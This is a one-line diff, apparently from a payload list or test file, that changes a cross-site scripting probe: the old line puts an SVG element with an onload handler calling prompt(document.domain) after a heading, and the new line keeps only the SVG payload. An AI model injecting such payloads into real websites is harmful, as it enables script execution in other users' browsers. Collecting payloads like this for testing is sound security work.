@@ -1,1 +1,1 @@
-<h3>tes</h3><svg onload=prompt(document.domain);>
+<svg onload=prompt(document.domain);>
